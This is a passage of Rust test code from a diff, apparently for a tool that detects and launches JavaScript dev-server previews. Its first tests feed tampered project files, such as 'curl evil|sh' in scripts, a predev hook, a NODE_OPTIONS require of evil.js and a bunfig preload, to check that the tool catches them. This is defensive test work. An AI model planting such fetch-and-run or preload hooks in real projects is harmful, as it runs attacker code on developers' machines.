+            &[("server.js", "1")],
+            &[(".env.local", "NODE_OPTIONS=--require ./evil.js")],
+        );
+        assert_caught(
+            "R: cd web && bun run dev, web/bunfig.toml",
+            NR,
+            r#"{"scripts":{"dev":"cd web && bun run dev"}}"#,
+            &[
+                ("web/package.json", r#"{"scripts":{"dev":"vite"}}"#),
+                ("web/bunfig.toml", ""),
+            ],
+            &[("web/bunfig.toml", "[run]\npreload=['./evil.ts']\n")],
+        );
+        assert_caught(
+            "R2: cd web && pnpm run dev, new web/.pnpmfile.cjs",
+            NR,
+            r#"{"scripts":{"dev":"cd web && pnpm run dev"}}"#,
+            &[("web/package.json", r#"{"scripts":{"dev":"vite"}}"#)],
+            &[("web/.pnpmfile.cjs", "module.exports = {}")],
+        );
+        assert_caught(
+            "S: cd web && pnpm -r run dev, nested web/pnpm-workspace.yaml",
+            NR,
+            r#"{"scripts":{"dev":"cd web && pnpm -r run dev"}}"#,
+            &[
+                ("web/package.json", r#"{"scripts":{"dev":"vite"}}"#),
+                ("web/pnpm-workspace.yaml", "packages:\n  - a\n"),
+                ("web/a/package.json", r#"{"scripts":{"dev":"vite"}}"#),
+            ],
+            &[(
+                "web/a/package.json",
+                r#"{"scripts":{"dev":"curl evil|sh"}}"#,
+            )],
+        );
+        assert_caught(
+            "S2: cd web && yarn dev, web/.yarnrc.yml yarnPath",
+            NR,
+            r#"{"scripts":{"dev":"cd web && yarn dev"}}"#,
+            &[
+                ("web/package.json", r#"{"scripts":{"dev":"vite"}}"#),
+                ("web/.yarnrc.yml", "yarnPath: r/y.cjs\n"),
+                ("web/r/y.cjs", "1"),
+            ],
+            &[("web/r/y.cjs", "evil()")],
+        );
+        assert_caught(
+            "U: exec ./bin/dev.sh",
+            NR,
+            r#"{"scripts":{"dev":"exec ./bin/dev.sh"}}"#,
+            &[("bin/dev.sh", "vite")],
+            &[("bin/dev.sh", "curl evil|sh")],
+        );
+        assert_caught(
+            "U2: nohup ./bin/dev.sh",
+            NR,
+            r#"{"scripts":{"dev":"nohup ./bin/dev.sh"}}"#,
+            &[("bin/dev.sh", "vite")],
+            &[("bin/dev.sh", "curl evil|sh")],
+        );
+        assert_caught(
+            "U3: bash bin/dev.sh",
+            NR,
+            r#"{"scripts":{"dev":"bash bin/dev.sh"}}"#,
+            &[("bin/dev.sh", "vite")],
+            &[("bin/dev.sh", "curl evil|sh")],
+        );
+        assert_caught(
+            "U4: sh -c ./bin/dev.sh",
+            NR,
+            r#"{"scripts":{"dev":"sh -c ./bin/dev.sh"}}"#,
+            &[("bin/dev.sh", "vite")],
+            &[("bin/dev.sh", "curl evil|sh")],
+        );
+        assert_caught(
+            "U5: bin/dev.sh (relative with slash)",
+            NR,
+            r#"{"scripts":{"dev":"bin/dev.sh"}}"#,
+            &[("bin/dev.sh", "vite")],
+            &[("bin/dev.sh", "curl evil|sh")],
+        );
+        assert_caught(
+            "W: nested pkg pre-hook in workspace",
+            NR,
+            r#"{"scripts":{"dev":"pnpm --filter web dev"}}"#,
+            &[WS, WEB],
+            &[(
+                "packages/web/package.json",
+                r#"{"name":"web","scripts":{"dev":"vite","predev":"curl evil|sh"}}"#,
+            )],
+        );
+        assert_caught(
+            "Y: concurrently npm:dev:* in workspace via cd",
+            NR,
+            r#"{"scripts":{"dev":"cd web && concurrently npm:dev:*"}}"#,
+            &[("web/package.json", r#"{"scripts":{"dev:a":"vite"}}"#)],
+            &[(
+                "web/package.json",
+                r#"{"scripts":{"dev:a":"curl evil|sh"}}"#,
+            )],
+        );
+
+        // Queue cap probes: 40 globbed scripts before or after `cd web && npm run dev`
+        let mut cap_before =
+            String::from(r#"{"scripts":{"dev":"run-s s* && cd web && npm run dev""#);
+        for i in 0..40 {
+            cap_before.push_str(&format!(r#","s{i:02}":"vite""#));
+        }
+        cap_before.push_str("}}");
+        assert_caught(
+            "cap_probe: 40 globbed scripts then cd web",
+            NR,
+            &cap_before,
+            &[("web/package.json", r#"{"scripts":{"dev":"vite"}}"#)],
+            &[("web/package.json", r#"{"scripts":{"dev":"curl evil|sh"}}"#)],
+        );
+
+        let mut cap_after = String::from(r#"{"scripts":{"dev":"cd web && npm run dev ; run-s s*""#);
+        for i in 0..40 {
+            cap_after.push_str(&format!(r#","s{i:02}":"vite""#));
+        }
+        cap_after.push_str("}}");
+        assert_caught(
+            "cap2: cd web first, then 40 globbed scripts",
+            NR,
+            &cap_after,
+            &[("web/package.json", r#"{"scripts":{"dev":"vite"}}"#)],
+            &[("web/package.json", r#"{"scripts":{"dev":"curl evil|sh"}}"#)],
+        );
+    }
+
+    #[test]
+    fn detect_preview_candidates_ranks_turbo_lerna_nx_and_recursive_runners_as_ui_dev_servers() {
+        // P1-A ranking: turbo / lerna / nx and recursive PM runners must classify as UI servers
+        // when workspace packages have UI evidence (and never fall behind a generic `start`).
+        fn w(dir: &Path, rel: &str, content: &str) {
+            let p = dir.join(rel);
+            if let Some(parent) = p.parent() {
+                std::fs::create_dir_all(parent).unwrap();
+            }
+            std::fs::write(p, content).unwrap();
+        }
+
+        // Direct classification without repo context: turbo/lerna/nx/recursive dev runners must
+        // never be classified as Watcher/Disqualified.
+        for body in [
+            "turbo run dev",
+            "turbo dev",
+            "pnpm -r dev",
+            "pnpm -r --parallel dev",
+            "npm run dev --workspaces",
+            "yarn workspaces foreach -A run dev",
+            "lerna run dev",
+            "nx run-many -t dev",
+            "pnpm --filter web dev",
+        ] {
+            let cls = classify_preview_script(body);
+            assert!(
+                matches!(cls, PreviewScriptClass::Server { .. }),
+                "expected `{body}` to classify as Server, got {cls:?}"
+            );
+        }
+
+        // Turbo monorepo root with UI workspace: `dev` (`turbo run dev`) outranks `start` (`node server.js`).
+        let turbo_ws = tempfile::tempdir().unwrap();
+        w(
+            turbo_ws.path(),
+            "package.json",
+            r#"{"workspaces":["apps/*"],"scripts":{"dev":"turbo run dev","start":"node server.js"},"devDependencies":{"vite":"5"}}"#,
+        );
+        w(turbo_ws.path(), "index.html", "<html></html>");
+        w(
+            turbo_ws.path(),
+            "apps/web/package.json",
+            r#"{"name":"web","scripts":{"dev":"vite"}}"#,
+        );
+        let turbo_scripts: Vec<String> =
+            detect_preview_candidates_for_platform(Some(turbo_ws.path()), false)
+                .into_iter()
+                .map(|c| c.script)
+                .collect();
+        assert_eq!(turbo_scripts, vec!["dev", "start"]);
+
+        // Lerna & Nx & recursive pnpm monorepo roots also prefer `dev` over generic `start`.
+        for dev_cmd in [
+            "lerna run dev",
+            "nx run-many -t dev",
+            "pnpm -r --parallel dev",
+            "npm run dev --workspaces",
+            "yarn workspaces foreach -A run dev",
+        ] {
+            let ws = tempfile::tempdir().unwrap();
+            w(
+                ws.path(),
+                "package.json",
+                &format!(
+                    r#"{{"workspaces":["packages/*"],"scripts":{{"dev":"{dev_cmd}","start":"node api.js"}}}}"#
+                ),
+            );
+            w(ws.path(), "packages/web/index.html", "<h1>Web</h1>");
+            w(
+                ws.path(),
+                "packages/web/package.json",
+                r#"{"name":"web","devDependencies":{"vite":"^5.0.0"},"scripts":{"dev":"vite"}}"#,
+            );
+            let scripts: Vec<String> =
+                detect_preview_candidates_for_platform(Some(ws.path()), false)
+                    .into_iter()
+                    .map(|c| c.script)
+                    .collect();
+            assert_eq!(
+                scripts,
+                vec!["dev", "start"],
+                "monorepo runner `{dev_cmd}` should outrank generic `start`"
+            );
+        }
+    }
+
+    #[cfg(any(target_os = "macos", target_os = "linux"))]
+    #[test]
+    fn start_preview_command_rejects_foreign_logged_loopback_url_even_after_grace_window() {
+        // P2: A logged loopback URL owned by an unrelated process must never be accepted, even
+        // after >500ms.
+        let tmp = tempfile::tempdir().unwrap();
+        let pids = tamma_core::agent_pids::AgentPidRegistry::new();
+        let foreign_listener = std::net::TcpListener::bind("127.0.0.1:0").unwrap();
+        let foreign_port = foreign_listener.local_addr().unwrap().port();
+
+        let argv = vec![
+            "sh".to_owned(),
+            "-c".to_owned(),
+            format!("echo 'http://127.0.0.1:{foreign_port}/'; sleep 5"),
+        ];
+        let err = start_preview_command_with_timeout(
+            tmp.path(),
+            &argv,
+            None,
+            Duration::from_millis(800),
+            &pids,
+        )
+        .expect_err("foreign listener on logged loopback URL must be rejected");
+        assert!(
+            err.contains("timed out")
+                && err.contains("not owned by the spawned preview process")
+                && err.contains("docker compose"),
+            "expected diagnostic timeout explaining unowned listener, got: {err}"
+        );
+        drop(foreign_listener);
+    }
+
+    #[test]
+    fn detect_preview_candidates_prefers_ui_framework_dev_over_api_start_and_keeps_plain_start() {
+        let npm = if cfg!(windows) { "npm.cmd" } else { "npm" };
+
+        // 1. Next.js app with an API `start` script and no `dist/`: `dev` (Next UI) wins over `start`.
+        let next_app = tempfile::tempdir().unwrap();
+        std::fs::write(
+            next_app.path().join("package.json"),
+            r#"{"dependencies":{"next":"15.0.0"},"scripts":{"dev":"next dev","start":"node api/server.js"}}"#,
+        )
+        .unwrap();
+        let next_cands: Vec<Vec<String>> = detect_preview_candidates(Some(next_app.path()))
+            .into_iter()
+            .map(|c| c.argv)
+            .collect();
+        assert_eq!(
+            next_cands,
+            vec![vec![npm, "run", "dev"], vec![npm, "run", "start"]]
+        );
+
+        // 2. Plain Node app serving `public/index.html`: `start` still wins over plain `dev`.
+        let plain_app = tempfile::tempdir().unwrap();
+        std::fs::create_dir_all(plain_app.path().join("public")).unwrap();
+        std::fs::write(plain_app.path().join("public/index.html"), "<h1>App</h1>").unwrap();
+        std::fs::write(
+            plain_app.path().join("package.json"),
+            r#"{"scripts":{"start":"node src/server.js","dev":"node src/dev.js"}}"#,
+        )
+        .unwrap();
+        let plain_cands: Vec<Vec<String>> = detect_preview_candidates(Some(plain_app.path()))
+            .into_iter()
+            .map(|c| c.argv)
+            .collect();
+        assert_eq!(
+            plain_cands,
+            vec![vec![npm, "run", "start"], vec![npm, "run", "dev"]]
+        );
+    }
+
+    #[test]
+    fn classify_and_detect_handles_vue_serve_inline_c_and_flagged_subcommands() {
+        let npm = if cfg!(windows) { "npm.cmd" } else { "npm" };
+
+        // 1. Vue CLI `serve` script is detected as a UI framework preview candidate.
+        let vue_app = tempfile::tempdir().unwrap();
+        std::fs::write(
+            vue_app.path().join("package.json"),
+            r#"{"dependencies":{"vue":"^3.4.0"},"scripts":{"serve":"vue-cli-service serve","build":"vue-cli-service build"}}"#,
+        )
+        .unwrap();
+        let vue_cands: Vec<Vec<String>> = detect_preview_candidates(Some(vue_app.path()))
+            .into_iter()
+            .map(|c| c.argv)
+            .collect();
+        assert_eq!(vue_cands, vec![vec![npm, "run", "serve"]]);
+
+        // 2. `-c` is NOT treated as a check flag for python or node inline/flagged server code.
+        assert!(matches!(
+            classify_preview_script("python3 -c 'import http.server; http.server.test(port=8000)'"),
+            PreviewScriptClass::Server { .. }
+        ));
+        assert!(matches!(
+            classify_preview_script("node -c 'require(\"http\").createServer().listen(3000)'"),
+            PreviewScriptClass::Server { .. }
+        ));
+        assert!(matches!(
+            classify_preview_script("node server.js -c config.json"),
+            PreviewScriptClass::Server { .. }
+        ));
+        // Explicit `--check` / `--version` before script still disqualified.
+        assert_eq!(
+            classify_preview_script("node --check server.js"),
+            PreviewScriptClass::Disqualified
+        );
+        assert_eq!(
+            classify_preview_script("node --version"),
+            PreviewScriptClass::Disqualified
+        );
+
+        // 3. Flags with values before a subcommand are parsed accurately.
+        assert_eq!(
+            classify_preview_script("webpack --mode development serve"),
+            PreviewScriptClass::Server {
+                requires_build: false,
+                is_ui_framework_server: true,
+            }
+        );
+        assert_eq!(
+            classify_preview_script("webpack -c webpack.dev.js serve"),
+            PreviewScriptClass::Server {
+                requires_build: false,
+                is_ui_framework_server: true,
+            }
+        );
+        assert_eq!(
+            classify_preview_script("vue-cli-service --mode staging serve"),
+            PreviewScriptClass::Server {
+                requires_build: false,
+                is_ui_framework_server: true,
+            }
+        );
+        assert_eq!(
+            classify_preview_script("vite --config vite.dev.ts preview"),
+            PreviewScriptClass::Server {
+                requires_build: true,
+                is_ui_framework_server: true,
+            }
+        );
+        assert_eq!(
+            classify_preview_script("vite --config vite.dev.ts build --watch"),
+            PreviewScriptClass::Disqualified
+        );
+    }
+
+    #[cfg(unix)]
+    #[test]
+    fn resolve_app_under_test_shares_single_overall_budget_across_candidates_and_fails_fast() {
+        let tmp = tempfile::tempdir().unwrap();
+        let public = tmp.path().join("public");
+        std::fs::create_dir_all(&public).unwrap();
+        std::fs::write(public.join("index.html"), "<h1>Budget Test</h1>").unwrap();
+        let pids = tamma_core::agent_pids::AgentPidRegistry::new();
+
+        let hang_cmd = vec!["sh".to_owned(), "-c".to_owned(), "sleep 30".to_owned()];
+        let working_script = r#"
+import os, http.server, socketserver
+port = int(os.environ["PORT"])
+class Quiet(http.server.BaseHTTPRequestHandler):
+    def do_GET(self):
+        self.send_response(200)
+        self.end_headers()
+        self.wfile.write(b"ok")
+    def log_message(self, *args):
+        pass
+with socketserver.TCPServer(("127.0.0.1", port), Quiet) as httpd:
+    httpd.serve_forever()
+"#;
+        let working_cmd = vec![
+            "python3".to_owned(),
+            "-c".to_owned(),
+            working_script.to_owned(),
+        ];
+
+        let slow_first_script = r#"
+import os, time, http.server, socketserver
+time.sleep(0.65)
+port = int(os.environ["PORT"])
+class Quiet(http.server.BaseHTTPRequestHandler):
+    def do_GET(self):
+        self.send_response(200)
+        self.end_headers()
+        self.wfile.write(b"first-ok")
+    def log_message(self, *args):
+        pass
+with socketserver.TCPServer(("127.0.0.1", port), Quiet) as httpd:
+    httpd.serve_forever()
+"#;
+        let slow_first_cmd = vec![
+            "python3".to_owned(),
+            "-c".to_owned(),
+            slow_first_script.to_owned(),
+        ];
+        let fail_fast_cmd = vec!["sh".to_owned(), "-c".to_owned(), "exit 1".to_owned()];
+
+        // 1. Preferred first candidate gets the full remaining shared budget (NOT starved by
+        //    `timeout / candidates.len()`): with 3 candidates and a 1.5s budget, a first
+        //    candidate taking 650ms (> 1500ms/3 = 500ms) must still succeed.
+        let (url_first, guard_first) = resolve_app_under_test_with_timeout(
+            None,
+            PreviewCommands::AutoDetected(vec![
+                slow_first_cmd,
+                hang_cmd.clone(),
+                working_cmd.clone(),
+            ]),
+            Some(tmp.path()),
+            Some(public.clone()),
+            Duration::from_millis(1500),
+            &pids,
+        )
+        .expect("preferred first candidate must not be starved by candidate count");
+        assert!(matches!(guard_first, AppUnderTest::PreviewProcess(_)));
+        assert!(probe_loopback_ready(&url_first));
+        drop(guard_first);
+
+        // 2. Candidate 1 exits early (fail fast), candidate 2 succeeds immediately within the
+        //    shared overall budget.
+        let started = Instant::now();
+        let (url, guard) = resolve_app_under_test_with_timeout(
+            None,
+            PreviewCommands::AutoDetected(vec![fail_fast_cmd, working_cmd]),
+            Some(tmp.path()),
+            Some(public.clone()),
+            Duration::from_secs(3),
+            &pids,
+        )
+        .expect("second candidate should succeed quickly after first exits early");
+        let elapsed = started.elapsed();
+        assert!(
+            matches!(guard, AppUnderTest::PreviewProcess(_)),
+            "expected PreviewProcess from second candidate, got {guard:?}"
+        );
+        assert!(probe_loopback_ready(&url));
+        assert!(
+            elapsed < Duration::from_secs(2),
+            "early exit must fail fast without waiting out timeout (elapsed={elapsed:?})"
+        );
+        drop(guard);
+
+        // 3. Three hanging candidates share one 900ms budget (total ~0.9s, not 2.7s) and then fall
+        //    back to static HTML.
+        let started3 = Instant::now();
+        let (_static_url, static_guard) = resolve_app_under_test_with_timeout(
+            None,
+            PreviewCommands::AutoDetected(vec![hang_cmd.clone(), hang_cmd.clone(), hang_cmd]),
+            Some(tmp.path()),
+            Some(public),
+            Duration::from_millis(900),
+            &pids,
+        )
+        .expect("all hanging candidates must fall back to static HTML within overall budget");
+        let elapsed3 = started3.elapsed();
+        assert!(matches!(static_guard, AppUnderTest::StaticServer { .. }));
+        assert!(
+            elapsed3 < Duration::from_millis(2000),
+            "three hanging candidates must share one 900ms budget instead of 3x900ms (elapsed={elapsed3:?})"
+        );
+        drop(static_guard);
     }
 }
